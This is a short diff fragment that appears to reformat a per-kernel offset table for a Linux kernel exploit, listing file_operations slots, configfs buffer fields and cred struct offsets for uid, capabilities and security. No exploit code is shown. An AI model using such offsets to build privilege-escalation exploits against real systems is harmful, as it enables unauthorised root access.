+-  .fops_llseek=0x08, .fops_read=0x10, .fops_write=0x18, .fops_read_iter=0x20,
+-  .fops_write_iter=0x28, .fops_ioctl=0x50, .fops_compat_ioctl=0x58,
+-  .fops_mmap=0x60, .fops_open=0x70, .fops_release=0x80,
+-  .fops_splice_read=0xC8, .fops_show_fdinfo=0xE0,
+-  .cfg_page_off=0x10, .cfg_needs_read_fill_off=0x48,
+-  .cfg_bin_buffer_off=0x50, .cfg_bin_buffer_size_off=0x58, .cfg_cb_max_size_off=0x5C,
+-  .cred_uid_off=4, .cred_securebits_off=0x24, .cred_caps_off=0x28, .cred_security_off=0x78,
+-  .task_usage=0x30,
+-  .fops_no_iter=1, .mcast_route=1, .dm_va_absolute=1,
++  .cfg_page_off=0x10,
++  .cfg_needs_read_fill_off=0x48,
++  .cfg_bin_buffer_off=0x50,
++  .cfg_bin_buffer_size_off=0x58,
++  .cfg_cb_max_size_off=0x5C,
++  .cred_uid_off=4,
++  .cred_securebits_off=0x24,
++  .cred_caps_off=0x28,
++  .cred_security_off=0x78,
++  .fops_no_iter=1,
++  .mcast_route=1,
++  .dm_va_absolute=1,
+ ),
